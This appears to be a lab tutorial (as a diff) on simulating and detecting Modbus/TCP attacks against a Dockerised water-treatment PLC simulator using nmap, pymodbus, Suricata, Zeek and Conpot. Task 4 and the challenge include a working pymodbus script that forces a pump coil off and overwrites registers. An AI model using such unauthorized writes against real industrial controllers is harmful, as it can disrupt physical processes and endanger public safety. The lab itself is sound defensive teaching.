@@ -1,0 +1,554 @@
+Simulating and Detecting Attacks on a Modbus/SCADA Network with Suricata and Zeek
+Overview
+In this lab you will build a miniature Industrial Control System (ICS) network inside Docker, generate both legitimate and malicious Modbus/TCP traffic, and then detect that malicious activity using network security monitoring (NSM) tools. You will act both as the attacker (using nmap Modbus scripts and a custom pymodbus client) and as the defender (using Suricata signatures and Zeek protocol analysis).
+The scenario: a water-treatment control network exposes a Modbus/TCP PLC. A defender has deployed an IDS sensor on the network span. You will simulate reconnaissance and unauthorized write attacks against the PLC, then prove that Suricata and Zeek both flag the activity. You will also deploy a Conpot ICS honeypot to observe attacker behaviour.
+• Estimated time: 2.5 to 3 hours
+• Difficulty: Intermediate
+What you will build:
+• A pymodbus-based PLC simulator (the "control device")
+• A Conpot ICS honeypot (a deceptive Modbus/S7/SNMP target)
+• Attacker tooling: nmap Modbus NSE scripts and a custom pymodbus attack script
+• A defensive stack: Suricata with a custom Modbus rule and Zeek with the Modbus analyzer
+• Offline PCAP analysis with tshark
+Learning Objectives
+By the end of this lab you will be able to:
+1. Deploy a controllable Modbus/TCP target and generate normal process traffic.
+2. Perform ICS reconnaissance with nmap Modbus NSE scripts and interpret the results.
+3. Execute an unauthorized Modbus coil/register write and understand why it is dangerous.
+4. Capture ICS traffic to PCAP and dissect Modbus function codes with tshark.
+5. Write and tune a Suricata rule to detect Modbus writes and scans.
+6. Use Zeek to produce protocol-aware modbus.log records for threat hunting.
+7. Deploy and interpret an ICS honeypot (Conpot) as a detection control.
+Prerequisites
+• Ubuntu 22.04 LTS server, SSH terminal access.
+• Non-root user with passwordless sudo.
+• Internet access for apt, pip, docker pull.
+• Basic comfort with bash, Docker, and TCP/IP concepts.
+Confirm your environment:
+lsb_release -a
+whoami
+sudo -n true && echo "passwordless sudo OK"
+Expected output (key lines):
+Description:    Ubuntu 22.04.x LTS
+passwordless sudo OK
+Lab Environment Setup
+Step 1: Install base packages
+sudo apt-get update
+sudo apt-get install -y \
+  python3 python3-venv python3-pip \
+  nmap tshark git curl jq net-tools ca-certificates
+When tshark asks whether non-superusers should be able to capture packets, choose No (we will run capture with sudo in this lab):
+# If the dialog was skipped/non-interactive, this keeps behaviour predictable:
+echo "wireshark-common wireshark-common/install-setuid boolean false" | sudo debconf-set-selections
+Verify:
+nmap --version | head -1
+tshark --version | head -1
+Expected output (key lines):
+Nmap version 7.80 ( https://nmap.org )
+TShark (Wireshark) 3.6.x ...
+Step 2: Install Docker Engine
+# Skip if docker is already installed
+if ! command -v docker >/dev/null; then
+  sudo install -m 0755 -d /etc/apt/keyrings
+  curl -fsSL https://download.docker.com/linux/ubuntu/gpg | \
+    sudo gpg --dearmor -o /etc/apt/keyrings/docker.gpg
+  sudo chmod a+r /etc/apt/keyrings/docker.gpg
+  echo "deb [arch=$(dpkg --print-architecture) signed-by=/etc/apt/keyrings/docker.gpg] \
+    https://download.docker.com/linux/ubuntu $(. /etc/os-release && echo "$VERSION_CODENAME") stable" | \
+    sudo tee /etc/apt/sources.list.d/docker.list > /dev/null
+  sudo apt-get update
+  sudo apt-get install -y docker-ce docker-ce-cli containerd.io docker-compose-plugin
+fi
+sudo usermod -aG docker "$USER"
+Because group membership only applies to new logins, use sudo docker for the rest of this lab unless you log out and back in.
+Verify:
+sudo docker run --rm hello-world | grep -i "working"
+Expected output:
+Hello from Docker!
+This message shows that your installation appears to be working correctly.
+Step 3: Create a working directory and a Python virtual environment
+mkdir -p ~/scada-lab/{pcaps,zeek-logs,suricata,scripts}
+cd ~/scada-lab
+python3 -m venv .venv
+source .venv/bin/activate
+pip install --upgrade pip
+pip install "pymodbus==3.6.9"
+Verify:
+python -c "import pymodbus; print('pymodbus', pymodbus.__version__)"
+Expected output:
+pymodbus 3.6.9
+Step 4: Create a dedicated Docker network
+A dedicated bridge gives us predictable IPs for the PLC, honeypot and sensor.
+sudo docker network create --subnet 172.30.0.0/24 scada-net
+Verify:
+sudo docker network inspect scada-net -f '{{(index .IPAM.Config 0).Subnet}}'
+Expected output:
+172.30.0.0/24
+Task 1: Deploy a Modbus/TCP PLC Simulator
+You will run a pymodbus server that behaves like a PLC: it exposes coils (digital outputs, e.g. pump ON/OFF) and holding registers (setpoints, e.g. tank level thresholds). This is the "process" you must protect.
+Step 1: Write the PLC simulator
+cat <<'EOF' > ~/scada-lab/scripts/plc_server.py
+#!/usr/bin/env python3
+"""Minimal Modbus/TCP PLC simulator for the SCADA detection lab.
+Exposes:
+  - Coils 0..9        : pump/valve states (0/1)
+  - Holding regs 0..9 : setpoints / tank level values
+Listens on 0.0.0.0:5020 (unprivileged) so it can run as non-root.
+"""
+import logging
+from pymodbus.datastore import (
+    ModbusSequentialDataBlock,
+    ModbusSlaveContext,
+    ModbusServerContext,
+)
+from pymodbus.server import StartTcpServer
+logging.basicConfig(level=logging.INFO)
+log = logging.getLogger("plc")
+def build_context():
+    # Initialise a small, realistic data map.
+    # Coil 0 = main pump (ON), the rest OFF.
+    coils = ModbusSequentialDataBlock(0, [1, 0, 0, 0, 0, 0, 0, 0, 0, 0])
+    # Holding reg 0 = tank level 42%, reg 1 = high alarm setpoint 80.
+    hregs = ModbusSequentialDataBlock(0, [42, 80, 0, 0, 0, 0, 0, 0, 0, 0])
+    discrete = ModbusSequentialDataBlock(0, [0] * 10)
+    inputs = ModbusSequentialDataBlock(0, [0] * 10)
+    slave = ModbusSlaveContext(di=discrete, co=coils, hr=hregs, ir=inputs)
+    return ModbusServerContext(slaves=slave, single=True)
+if __name__ == "__main__":
+    ctx = build_context()
+    log.info("PLC simulator starting on 0.0.0.0:5020")
+    StartTcpServer(context=ctx, address=("0.0.0.0", 5020))
+EOF
+Step 2: Run the PLC in its own container so it sits on scada-net
+We run the Python server inside a lightweight Python container that mounts our scripts. This keeps the PLC on the Docker network where the sensor can see it.
+sudo docker run -d --name plc \
+  --network scada-net --ip 172.30.0.10 \
+  -v ~/scada-lab/scripts:/scripts \
+  -w /scripts \
+  python:3.11-slim \
+  bash -c "pip install --no-cache-dir pymodbus==3.6.9 >/dev/null 2>&1 && python plc_server.py"
+Wait for pip to finish inside the container (about 20-40 seconds):
+sleep 40
+sudo docker logs plc 2>&1 | tail -5
+Expected output (key line):
+INFO:plc:PLC simulator starting on 0.0.0.0:5020
+Step 3: Confirm the PLC answers Modbus from a client
+cat <<'EOF' > ~/scada-lab/scripts/plc_read.py
+#!/usr/bin/env python3
+import sys
+from pymodbus.client import ModbusTcpClient
+host = sys.argv[1] if len(sys.argv) > 1 else "172.30.0.10"
+c = ModbusTcpClient(host, port=5020)
+assert c.connect(), "cannot connect"
+coils = c.read_coils(0, 10, slave=1)
+hregs = c.read_holding_registers(0, 10, slave=1)
+print("coils  :", coils.bits)
+print("hregs  :", hregs.registers)
+c.close()
+EOF
+python ~/scada-lab/scripts/plc_read.py 172.30.0.10
+Expected output:
+coils  : [True, False, False, False, False, False, False, False, False, False]
+hregs  : [42, 80, 0, 0, 0, 0, 0, 0, 0, 0]
+Verification
+sudo docker ps --filter name=plc --format '{{.Names}} {{.Status}}'
+python ~/scada-lab/scripts/plc_read.py 172.30.0.10 | grep -q "\[True, False" && echo "PLC OK"
+Expected output:
+plc Up ... 
+PLC OK
+Task 2: Generate Legitimate Process Traffic (Baseline)
+A SCADA HMI polls the PLC constantly. To detect anomalies you need a baseline of normal traffic. You will write a poller that continuously reads values, so your later captures contain realistic background noise.
+Step 1: Write the baseline poller
+cat <<'EOF' > ~/scada-lab/scripts/hmi_poll.py
+#!/usr/bin/env python3
+"""Simulated HMI: polls the PLC every 2 seconds with legitimate READ requests."""
+import time, sys
+from pymodbus.client import ModbusTcpClient
+HOST = sys.argv[1] if len(sys.argv) > 1 else "172.30.0.10"
+c = ModbusTcpClient(HOST, port=5020)
+if not c.connect():
+    print("HMI: cannot connect to PLC"); sys.exit(1)
+print(f"HMI polling {HOST}:5020 (Ctrl-C to stop)")
+try:
+    while True:
+        lvl = c.read_holding_registers(0, 1, slave=1)
+        pump = c.read_coils(0, 1, slave=1)
+        print(f"tank_level={lvl.registers[0]}  pump_on={pump.bits[0]}")
+        time.sleep(2)
+except KeyboardInterrupt:
+    pass
+finally:
+    c.close()
+EOF
+Step 2: Run the poller in the background
+cd ~/scada-lab
+source .venv/bin/activate
+nohup python scripts/hmi_poll.py 172.30.0.10 > hmi.log 2>&1 &
+echo $! > hmi.pid
+sleep 6
+cat hmi.log
+Expected output (key lines):
+HMI polling 172.30.0.10:5020 (Ctrl-C to stop)
+tank_level=42  pump_on=True
+tank_level=42  pump_on=True
+tank_level=42  pump_on=True
+Verification
+ps -p "$(cat hmi.pid)" -o pid=,comm= && echo "poller running"
+grep -c "tank_level=42" hmi.log
+Expected output:
+   <pid> python
+poller running
+3
+(The count grows over time; any number >= 2 is fine.)
+Task 3: ICS Reconnaissance with nmap Modbus NSE Scripts
+Attackers enumerate ICS devices before acting. nmap ships a modbus-discover script that queries function code 0x2B/0x0E (Read Device Identification) and probes unit IDs.
+Step 1: Confirm the NSE script is present
+locate modbus-discover.nse 2>/dev/null || find / -name 'modbus-discover.nse' 2>/dev/null
+Expected output:
+/usr/share/nmap/scripts/modbus-discover.nse
+Step 2: Scan the PLC
+Our PLC listens on port 5020, so we point nmap there explicitly.
+sudo nmap -p 5020 --script modbus-discover \
+  --script-args='modbus-discover.aggressive=true' 172.30.0.10
+Expected output (key lines):
+PORT     STATE SERVICE
+5020/tcp open  unknown
+| modbus-discover:
+|   sid 0x1:
+|_    Slave ID data: ...
+Note: pymodbus may not answer the Device Identification request, in which case you will still see the port open and at least the sid probe. The reconnaissance signal we care about is the port probe plus the Modbus request pattern, which we will detect later.
+Step 3: Do a broader service scan (attacker fingerprinting)
+sudo nmap -sV -p 5020 172.30.0.10
+Expected output (key lines):
+PORT     STATE SERVICE VERSION
+5020/tcp open  ...
+Verification
+sudo nmap -p 5020 --script modbus-discover 172.30.0.10 -oN ~/scada-lab/recon.txt
+grep -q "5020/tcp open" ~/scada-lab/recon.txt && echo "recon captured"
+Expected output:
+recon captured
+Task 4: Execute and Capture an Unauthorized Modbus Write Attack
+The most dangerous ICS attack is an unauthorized write: changing a coil to stop a pump, or a register to spoof a setpoint. Modbus has no authentication, so any client who can reach port 5020 can do this. You will capture the attack to a PCAP.
+Step 1: Start a packet capture on the Docker bridge
+Find the bridge interface for scada-net and capture Modbus traffic to a PCAP.
+BR=$(sudo docker network inspect scada-net -f '{{.Id}}' | cut -c1-12)
+IFACE="br-$BR"
+echo "capturing on $IFACE"
+sudo tshark -i "$IFACE" -f "tcp port 5020" -a duration:40 \
+  -w ~/scada-lab/pcaps/attack.pcap &
+TSHARK_PID=$!
+sleep 3
+Expected output (key lines):
+capturing on br-xxxxxxxxxxxx
+Capturing on 'br-xxxxxxxxxxxx'
+Step 2: Write the attack script
+Specification: the script must (a) connect to the PLC, (b) force coil 0 OFF (stop the pump), and (c) overwrite holding register 1 (the high-level alarm setpoint) with a dangerous value of 999. Fill in the TODOs.
+cat <<'EOF' > ~/scada-lab/scripts/attack_write.py
+#!/usr/bin/env python3
+"""ATTACK: unauthorized Modbus writes against the PLC.
+Spec:
+  1. Connect to the PLC on port 5020.
+  2. Write single coil 0 = False (function code 0x05) -> stop the pump.
+  3. Write single holding register 1 = 999 (function code 0x06) -> spoof alarm setpoint.
+  4. Read values back and print them to confirm the tamper.
+"""
+import sys
+from pymodbus.client import ModbusTcpClient
+HOST = sys.argv[1] if len(sys.argv) > 1 else "172.30.0.10"
+c = ModbusTcpClient(HOST, port=5020)
+if not c.connect():
+    print("attack: connection failed"); sys.exit(1)
+# TODO 1: stop the pump by writing coil 0 to False
+# rr = c.write_coil(...)
+# TODO 2: spoof the alarm setpoint by writing register 1 to 999
+# rr = c.write_register(...)
+# Read back to confirm
+coils = c.read_coils(0, 2, slave=1)
+hregs = c.read_holding_registers(0, 2, slave=1)
+print("after attack coils:", coils.bits[:2])
+print("after attack hregs:", hregs.registers[:2])
+c.close()
+EOF
+Now complete the TODOs. The correct lines are:
+sed -i 's|# rr = c.write_coil(...)|c.write_coil(0, False, slave=1)|' ~/scada-lab/scripts/attack_write.py
+sed -i 's|# rr = c.write_register(...)|c.write_register(1, 999, slave=1)|' ~/scada-lab/scripts/attack_write.py
+grep -n "write_" ~/scada-lab/scripts/attack_write.py
+Expected output:
+<n>:c.write_coil(0, False, slave=1)
+<n>:c.write_register(1, 999, slave=1)
+Step 3: Launch the attack
+python ~/scada-lab/scripts/attack_write.py 172.30.0.10
+Expected output:
+after attack coils: [False, False]
+after attack hregs: [999, 80]
+The pump (coil 0) is now OFF and the tank level register has been forced to 999: the process has been tampered with.
+Step 4: Let the capture finish
+wait $TSHARK_PID 2>/dev/null
+ls -l ~/scada-lab/pcaps/attack.pcap
+Expected output:
+-rw------- 1 root root <size> ... attack.pcap
+Verification
+# Confirm the write functions (FC 5 and FC 6) appear in the capture.
+sudo tshark -r ~/scada-lab/pcaps/attack.pcap -Y 'mbtcp && modbus.func_code in {5 6}' \
+  -T fields -e modbus.func_code 2>/dev/null | sort -u
+Expected output:
+5
+6
+If you see 5 and 6, the write attack was captured. (Function code 5 = Write Single Coil, 6 = Write Single Register.)
+Task 5: Detect the Attack with Suricata
+Suricata can inspect Modbus. You will install it, write a rule that fires on Modbus write function codes, and replay the captured PCAP through Suricata offline (deterministic and fast).
+Step 1: Install Suricata
+sudo apt-get install -y suricata
+suricata --build-info | grep -i -m1 "Suricata Config"
+suricata -V
+Expected output (key lines):
+This is Suricata version 6.0.x RELEASE
+Step 2: Create a custom Modbus rule set
+Suricata's modbus keyword lets us match on function codes. We alert on any write and on device-identification recon.
+mkdir -p ~/scada-lab/suricata/rules ~/scada-lab/suricata/output
+cat <<'EOF' > ~/scada-lab/suricata/rules/scada.rules
+# SID 1000001: any Modbus write to a coil or register is suspicious on a monitored segment
+alert modbus any any -> any 5020 (msg:"SCADA Modbus Write Single Coil (FC5)"; \
+  modbus:function 5; sid:1000001; rev:1;)
+alert modbus any any -> any 5020 (msg:"SCADA Modbus Write Single Register (FC6)"; \
+  modbus:function 6; sid:1000002; rev:1;)
+alert modbus any any -> any 5020 (msg:"SCADA Modbus Write Multiple Coils (FC15)"; \
+  modbus:function 15; sid:1000003; rev:1;)
+alert modbus any any -> any 5020 (msg:"SCADA Modbus Write Multiple Registers (FC16)"; \
+  modbus:function 16; sid:1000004; rev:1;)
+# SID 1000010: Read Device Identification recon
+alert modbus any any -> any 5020 (msg:"SCADA Modbus Read Device Identification (recon)"; \
+  modbus:function 43; sid:1000010; rev:1;)
+EOF
+Step 3: Create a minimal Suricata config that enables the Modbus parser on port 5020
+cat <<'EOF' > ~/scada-lab/suricata/suricata.yaml
+%YAML 1.1
+---
+default-log-dir: /tmp/suricata-lab
+outputs:
+  - eve-log:
+      enabled: yes
+      filetype: regular
+      filename: eve.json
+      types:
+        - alert
+app-layer:
+  protocols:
+    modbus:
+      enabled: yes
+      detection-ports:
+        dp: 5020
+default-rule-path: /home/REPLACE_USER/scada-lab/suricata/rules
+rule-files:
+  - scada.rules
+EOF
+# Insert the real username into the rule path
+sed -i "s|/home/REPLACE_USER|$HOME|" ~/scada-lab/suricata/suricata.yaml
+mkdir -p /tmp/suricata-lab
+Step 4: Run Suricata offline against the attack PCAP
+sudo rm -f /tmp/suricata-lab/eve.json
+sudo suricata -c ~/scada-lab/suricata/suricata.yaml \
+  -r ~/scada-lab/pcaps/attack.pcap 2>&1 | tail -5
+Expected output (key lines):
+... <notice> ... This is Suricata version 6.0.x RELEASE running in USER mode
+... <info> ... (W#01-attack.pcap) Starting file run for ...attack.pcap
+... Signatures loaded: ... 5 ...
+Step 5: Inspect the alerts
+sudo jq -r 'select(.event_type=="alert") | "\(.alert.signature_id)\t\(.alert.signature)"' \
+  /tmp/suricata-lab/eve.json | sort | uniq -c
+Expected output (key lines):
+   1 1000001 SCADA Modbus Write Single Coil (FC5)
+   1 1000002 SCADA Modbus Write Single Register (FC6)
+You have just detected the unauthorized coil and register writes.
+Verification
+sudo jq -r 'select(.event_type=="alert") | .alert.signature_id' /tmp/suricata-lab/eve.json \
+  | sort -u | tr '\n' ' '
+echo
+sudo grep -q 1000002 <(sudo jq -r '.alert.signature_id' /tmp/suricata-lab/eve.json 2>/dev/null) \
+  && echo "Suricata detected the register write"
+Expected output (key line):
+Suricata detected the register write
+Task 6: Protocol-Aware Hunting with Zeek
+Suricata gives you alerts; Zeek gives you a structured record of every Modbus transaction, which is invaluable for forensics and hunting. You will run Zeek against the same PCAP and read modbus.log.
+Step 1: Install Zeek via the official APT repository
+echo 'deb http://download.opensuse.org/repositories/security:/zeek/xUbuntu_22.04/ /' | \
+  sudo tee /etc/apt/sources.list.d/security:zeek.list
+curl -fsSL https://download.opensuse.org/repositories/security:zeek/xUbuntu_22.04/Release.key | \
+  sudo gpg --dearmor -o /etc/apt/trusted.gpg.d/security_zeek.gpg
+sudo apt-get update
+sudo apt-get install -y zeek
+Zeek installs under /opt/zeek. Add it to PATH for this session:
+export PATH=/opt/zeek/bin:$PATH
+zeek --version
+Expected output (key line):
+zeek version 6.x.x
+Step 2: Tell Zeek that port 5020 carries Modbus
+Zeek's Modbus analyzer defaults to TCP/502. We map our non-standard port with a small policy script.
+cat <<'EOF' > ~/scada-lab/zeek-logs/modbus-port.zeek
+# Register Modbus DPD on the lab port 5020
+const ports = { 5020/tcp } &redef;
+event zeek_init()
+    {
+    Analyzer::register_for_ports(Analyzer::ANALYZER_MODBUS, ports);
+    }
+EOF
+Step 3: Run Zeek over the attack PCAP
+cd ~/scada-lab/zeek-logs
+rm -f *.log
+zeek -r ~/scada-lab/pcaps/attack.pcap modbus-port.zeek
+ls -1 *.log
+Expected output (key lines):
+conn.log
+modbus.log
+packet_filter.log
+Step 4: Read the Modbus transaction log
+/opt/zeek/bin/zeek-cut -d ts id.orig_h id.resp_h func < ~/scada-lab/zeek-logs/modbus.log | head -20
+Expected output (key lines, order may vary):
+<timestamp> 172.30.0.1   172.30.0.10  READ_COILS
+<timestamp> 172.30.0.1   172.30.0.10  WRITE_SINGLE_COIL
+<timestamp> 172.30.0.1   172.30.0.10  WRITE_SINGLE_REGISTER
+<timestamp> 172.30.0.1   172.30.0.10  READ_HOLDING_REGISTERS
+Step 5: Hunt for write operations only
+/opt/zeek/bin/zeek-cut func < ~/scada-lab/zeek-logs/modbus.log | grep WRITE | sort | uniq -c
+Expected output:
+   1 WRITE_SINGLE_COIL
+   1 WRITE_SINGLE_REGISTER
+Verification
+test -f ~/scada-lab/zeek-logs/modbus.log && echo "modbus.log exists"
+/opt/zeek/bin/zeek-cut func < ~/scada-lab/zeek-logs/modbus.log \
+  | grep -q WRITE_SINGLE_REGISTER && echo "Zeek recorded the register write"
+Expected output:
+modbus.log exists
+Zeek recorded the register write
+Task 7: Deploy a Conpot ICS Honeypot as a Detection Control
+A honeypot is a deception/detection control: any interaction with it is inherently suspicious because it has no production purpose. You will deploy Conpot, which emulates a Modbus/S7/SNMP PLC, then attack it with nmap and read its logs.
+Step 1: Pull and run Conpot
+sudo docker pull honeynet/conpot:latest
+sudo docker run -d --name conpot \
+  --network scada-net --ip 172.30.0.20 \
+  honeynet/conpot:latest \
+  conpot --template default
+sleep 8
+sudo docker logs conpot 2>&1 | grep -i -m3 "modbus\|listening\|Serving"
+Expected output (key lines, wording varies by build):
+... Found and enabled ('modbus', ...) protocol.
+... Modbus server started on: ('0.0.0.0', 502)
+If the --template default form errors, the image may expect the template path. Use this fallback:
+sudo docker rm -f conpot 2>/dev/null
+sudo docker run -d --name conpot \
+  --network scada-net --ip 172.30.0.20 \
+  honeynet/conpot:latest \
+  conpot -t /usr/lib/python3/dist-packages/conpot/templates/default 2>/dev/null \
+  || sudo docker run -d --name conpot --network scada-net --ip 172.30.0.20 honeynet/conpot:latest
+sleep 8
+sudo docker logs conpot 2>&1 | tail -10
+Step 2: Probe the honeypot's Modbus (real port 502) with nmap
+sudo nmap -p 502 --script modbus-discover 172.30.0.20
+Expected output (key lines):
+PORT    STATE SERVICE
+502/tcp open  modbus
+| modbus-discover:
+|   sid 0x0:
+|     Slave ID data: ...
+|_    Device identification: ...
+Conpot answers Device Identification, unlike our bare pymodbus PLC, so you get richer fingerprint data: this is the attacker being deceived.
+Step 3: Read the honeypot interaction log
+sudo docker logs conpot 2>&1 | grep -i "modbus\|New connection\|172.30.0" | tail -15
+Expected output (key lines):
+... New connection from 172.30.0.1 ... modbus session ...
+... Modbus traffic from 172.30.0.1 ...
+Any entry here is an alert: legitimate operators never touch the honeypot.
+Verification
+sudo docker ps --filter name=conpot --format '{{.Names}} {{.Status}}'
+sudo nmap -p 502 172.30.0.20 -oG - | grep -q "502/open" && echo "Honeypot Modbus reachable"
+Expected output:
+conpot Up ...
+Honeypot Modbus reachable
+Troubleshooting
+Symptom	Cause	Fix
+plc container exits immediately	pip install inside container still running or failed	sudo docker logs plc; re-run the docker run for plc and wait 40s before testing
+python scripts/plc_read.py says "cannot connect"	PLC not ready or wrong IP	Confirm sudo docker ps shows plc Up; use IP 172.30.0.10; check sudo docker logs plc
+tshark: permission denied on interface	capture needs root	Run tshark with sudo as shown
+tshark shows no modbus.func_code	dissector keyed to port 502	tshark auto-detects on content, but you can force with -d tcp.port==5020,mbtcp
+nmap modbus-discover prints only "open", no slave data	pymodbus PLC does not reply to Device ID (FC 43)	Expected for the bare PLC; Conpot (Task 7) does reply
+Suricata: rule file not found	wrong path in suricata.yaml	Verify default-rule-path points to $HOME/scada-lab/suricata/rules (the sed step)
+Suricata loads 0 signatures	YAML indentation broken in heredoc	Re-create suricata.yaml exactly; check suricata -c ... -T test mode output
+Suricata produces no alerts	Modbus app-layer not enabled on port 5020	Ensure app-layer: protocols: modbus: detection-ports: dp: 5020 present
+zeek: command not found	/opt/zeek not in PATH	export PATH=/opt/zeek/bin:$PATH
+modbus.log not created by Zeek	DPD not bound to 5020	Pass modbus-port.zeek on the Zeek command line
+Conpot container restarting	template argument differs between builds	Use the fallback docker run with no template arg (Step 1)
+Challenge Extension
+Detect reconnaissance in near-real-time, not just from a PCAP. Run Suricata live on the Docker bridge, then launch an nmap write-many attack (FC 16) with a custom pymodbus script, and confirm SID 1000004 fires in eve.json as it happens.
+Starter specification:
+1. Get the bridge interface name: BR=$(sudo docker network inspect scada-net -f '{{.Id}}' | cut -c1-12); IFACE=br-$BR.
+2. Start Suricata live: sudo suricata -c ~/scada-lab/suricata/suricata.yaml -i "$IFACE" &
+3. Write attack_write_many.py using c.write_registers(2, [111, 222, 333], slave=1) (FC 16) against 172.30.0.10:5020.
+4. Tail alerts: sudo tail -f /tmp/suricata-lab/eve.json | jq -r 'select(.event_type=="alert").alert.signature'
+Expected: within a second of the attack you should see SCADA Modbus Write Multiple Registers (FC16). Stop Suricata with sudo pkill suricata when done.
+Validation Checklist
+Run this script to confirm every task succeeded:
+cat <<'EOF' > ~/scada-lab/validate.sh
+#!/usr/bin/env bash
+pass=0; fail=0
+check(){ if eval "$2" >/dev/null 2>&1; then echo "PASS: $1"; pass=$((pass+1)); else echo "FAIL: $1"; fail=$((fail+1)); fi; }
+ZC=/opt/zeek/bin/zeek-cut
+check "Task1 PLC container running"            'sudo docker ps --filter name=plc --filter status=running | grep -q plc'
+check "Task1 PLC answers Modbus reads"         'source ~/scada-lab/.venv/bin/activate && python ~/scada-lab/scripts/plc_read.py 172.30.0.10 | grep -q True'
+check "Task2 baseline poller logged reads"     'grep -q tank_level ~/scada-lab/hmi.log'
+check "Task3 recon output captured"            'grep -q "5020/tcp open" ~/scada-lab/recon.txt'
+check "Task4 attack script has write_coil"     'grep -q "write_coil(0, False" ~/scada-lab/scripts/attack_write.py'
+check "Task4 PCAP contains FC5"                'sudo tshark -r ~/scada-lab/pcaps/attack.pcap -Y "modbus.func_code==5" 2>/dev/null | grep -q .'
+check "Task4 PCAP contains FC6"                'sudo tshark -r ~/scada-lab/pcaps/attack.pcap -Y "modbus.func_code==6" 2>/dev/null | grep -q .'
+check "Task5 Suricata detected coil write"     'sudo jq -r ".alert.signature_id" /tmp/suricata-lab/eve.json 2>/dev/null | grep -q 1000001'
+check "Task5 Suricata detected register write" 'sudo jq -r ".alert.signature_id" /tmp/suricata-lab/eve.json 2>/dev/null | grep -q 1000002'
+check "Task6 Zeek modbus.log exists"           'test -f ~/scada-lab/zeek-logs/modbus.log'
+check "Task6 Zeek saw WRITE_SINGLE_REGISTER"   '$ZC func < ~/scada-lab/zeek-logs/modbus.log | grep -q WRITE_SINGLE_REGISTER'
+check "Task7 Conpot running"                   'sudo docker ps --filter name=conpot --filter status=running | grep -q conpot'
+check "Task7 Honeypot Modbus reachable"        'sudo nmap -p 502 172.30.0.20 -oG - | grep -q 502/open'
+echo "-----------------------------------"
+echo "PASSED: $pass   FAILED: $fail"
+EOF
+chmod +x ~/scada-lab/validate.sh
+~/scada-lab/validate.sh
+Expected output:
+PASS: Task1 PLC container running
+PASS: Task1 PLC answers Modbus reads
+PASS: Task2 baseline poller logged reads
+PASS: Task3 recon output captured
+PASS: Task4 attack script has write_coil
+PASS: Task4 PCAP contains FC5
+PASS: Task4 PCAP contains FC6
+PASS: Task5 Suricata detected coil write
+PASS: Task5 Suricata detected register write
+PASS: Task6 Zeek modbus.log exists
+PASS: Task6 Zeek saw WRITE_SINGLE_REGISTER
+PASS: Task7 Conpot running
+PASS: Task7 Honeypot Modbus reachable
+-----------------------------------
+PASSED: 13   FAILED: 0
+Cleanup
+# Stop the background HMI poller
+[ -f ~/scada-lab/hmi.pid ] && kill "$(cat ~/scada-lab/hmi.pid)" 2>/dev/null
+# Stop any live Suricata from the challenge
+sudo pkill suricata 2>/dev/null
+# Remove containers and network
+sudo docker rm -f plc conpot 2>/dev/null
+sudo docker network rm scada-net 2>/dev/null
+# Remove the Zeek APT source if you no longer need Zeek
+sudo rm -f /etc/apt/sources.list.d/security:zeek.list
+# Optional: remove the lab working directory and temp logs
+# rm -rf ~/scada-lab
+# sudo rm -rf /tmp/suricata-lab
+echo "cleanup done"
+Expected output:
+cleanup done
+Summary and Key Takeaways
+• Modbus is unauthenticated. Any host that can reach the PLC port can issue write commands (FC 5, 6, 15, 16) that change physical process state. Detection, not authentication, is often the first realistic control.
+• Baseline matters. By generating legitimate read-only polling traffic first, you created the context that makes write operations stand out as anomalies.
+• Reconnaissance leaves fingerprints. nmap's modbus-discover probes (including Read Device Identification, FC 43) are detectable patterns you can alert on.
+• Suricata gives you alerts. A handful of modbus:function rules, with the Modbus app-layer bound to the correct port, reliably flag write and recon activity. Offline PCAP replay makes rule development fast and repeatable.
+• Zeek gives you context. modbus.log records every transaction with source, destination and function name, which is what you need for threat hunting and incident forensics, not just alerting.
+• Honeypots are high-fidelity detectors. Conpot produces near-zero false positives: because it serves no production role, any interaction is by definition suspicious and worth investigating.
+• Defence in depth for ICS combines signature detection (Suricata/Snort), protocol logging (Zeek), packet forensics (tshark), and deception (Conpot). Each layer caught a different facet of the same attack in this lab.
+
+ 
